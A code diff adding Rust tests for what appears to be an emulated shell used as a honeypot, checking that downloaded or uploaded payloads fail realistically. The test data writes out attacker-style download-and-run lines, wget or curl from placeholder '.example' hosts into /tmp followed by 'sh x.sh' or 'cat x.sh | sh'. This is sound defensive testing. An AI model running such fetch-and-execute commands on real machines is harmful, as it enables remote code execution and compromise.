@@ -128,6 +128,77 @@ fn a_binary_runs_only_as_far_as_it_can() {
     );
 }
 
+const DASH_REFUSAL: &str = "1: Syntax error: \")\" unexpected\n";
+
+#[test]
+fn a_shell_refuses_a_downloaded_placeholder() {
+    let mut shell = Shell::new("root", "debian");
+    for host in 0..50 {
+        let url = format!("http://host{host}.example/x.sh");
+        for download in [
+            format!("cd /tmp; wget -q {url} -O x.sh"),
+            format!("cd /tmp; curl -s {url} -o x.sh"),
+        ] {
+            shell.execute(&download);
+            for (line, stderr, status) in [
+                ("sh x.sh", format!("x.sh: {DASH_REFUSAL}"), 2),
+                (
+                    "bash /tmp/x.sh",
+                    "/tmp/x.sh: /tmp/x.sh: cannot execute binary file\n".to_string(),
+                    126,
+                ),
+                ("cat x.sh | sh", format!("sh: {DASH_REFUSAL}"), 2),
+            ] {
+                let out = shell.execute(line);
+                assert_eq!((out.text, out.status), (stderr, status), "{line} {url}");
+                assert!(shell.captures.is_empty(), "{line} {url}");
+            }
+            let out = shell.execute("cat x.sh | bash");
+            assert_eq!(out.status, 2);
+            assert!(out
+                .stderr
+                .starts_with("bash: line 1: syntax error near unexpected token `)'\n"));
+            assert!(shell.captures.is_empty(), "{url}");
+        }
+    }
+}
+
+#[test]
+fn a_shell_refuses_an_uploaded_elf() {
+    let mut shell = Shell::new("root", "debian");
+    let tmp = shell.vfs.resolve(shell.vfs.root(), "/tmp").unwrap();
+    let header = &b"\x7fELF\x02\x01\x01\0\0\0"[..];
+    shell.vfs.add_file(tmp, "elf", header, 0o755, 0, 0);
+    let out = shell.execute("sh /tmp/elf");
+    assert_eq!(
+        (out.text, out.status),
+        (format!("/tmp/elf: {DASH_REFUSAL}"), 2)
+    );
+    assert_eq!(shell.execute("bash /tmp/elf").status, 126);
+}
+
+#[test]
+fn a_script_with_unusual_bytes_still_runs() {
+    let mut shell = Shell::new("root", "debian");
+    let tmp = shell.vfs.resolve(shell.vfs.root(), "/tmp").unwrap();
+    for (body, stdout) in [
+        (&b"# caf\xe9\r\n\techo ok\r\n"[..], "ok\n"),
+        ("echo 'grün ✓'\n".as_bytes(), "grün ✓\n"),
+        (b"echo '\x1b[31mred'\n", "\x1b[31mred\n"),
+        (
+            b"#!/bin/sh\necho ok\nexit 0\n\x1f\x8b\x08\0\0\x01(\n)\n",
+            "ok\n",
+        ),
+    ] {
+        shell.vfs.add_file(tmp, "x.sh", body, 0o644, 0, 0);
+        for line in ["sh /tmp/x.sh", "bash /tmp/x.sh", "cat /tmp/x.sh | sh"] {
+            let out = shell.execute(line);
+            assert_eq!((out.text.as_str(), out.status), (stdout, 0), "{line}");
+            assert!(!shell.captures.is_empty(), "{line}");
+        }
+    }
+}
+
 #[test]
 fn sh_dash_c_runs_the_whole_line() {
     let mut shell = Shell::new("root", "debian");
